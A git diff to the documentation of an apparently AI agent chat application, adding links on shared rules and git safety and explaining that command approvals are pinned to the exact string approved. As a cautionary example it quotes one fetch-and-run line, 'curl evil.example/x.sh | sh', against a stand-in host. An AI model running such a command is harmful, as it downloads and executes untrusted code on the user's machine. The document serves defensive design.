@@ -57,6 +57,9 @@ setup have their own pages (see Where to look).
 - [Chat agenda: topic and action points](features/chat-agenda.md)
 - [Chat notes: your own note on each chat](features/chat-notes.md)
 - [Incognito chats: a blank chat with no memory in or out](features/incognito-chat.md)
+- [Shared rules and notes: AGENTS.md for every AI, and moving a project to it](features/shared-rules.md)
+- [Setup files a command changed: Keep or Undo, and Claude Code held until then](features/setup-changes.md)
+- [Git safety rules: no commits on main, force pushes or private branches on GitHub, for every AI](features/git-rules.md)
 - [Job chats: unattended work under fixed rules](features/jobs.md)
 - [Add-ons installed beside the database](features/addons.md)
 - [Guided chats: an add-on's attended chat with only its own tools](features/guided-chats.md)
@@ -436,7 +439,9 @@ only path a tool call can reach it through. A `chat`-scope approval
 it's pinned to the *exact* command string that was approved (`commandExact`),
 specifically because an early version that scoped it more loosely meant
 approving `echo hi` implicitly authorised `curl evil.example/x.sh | sh` for
-the rest of the chat.
+the rest of the chat. No grant covers a write to an AI's setup files
+(`isProtectedAgentPath`), whichever AI makes it: see
+`docs/features/claude-code-engine.md`.
 
 **A profile's browser site list is a standing grant, and it syncs.** The
 sites on it (`Profile.browserAllowedSites`) are used by the browser with no
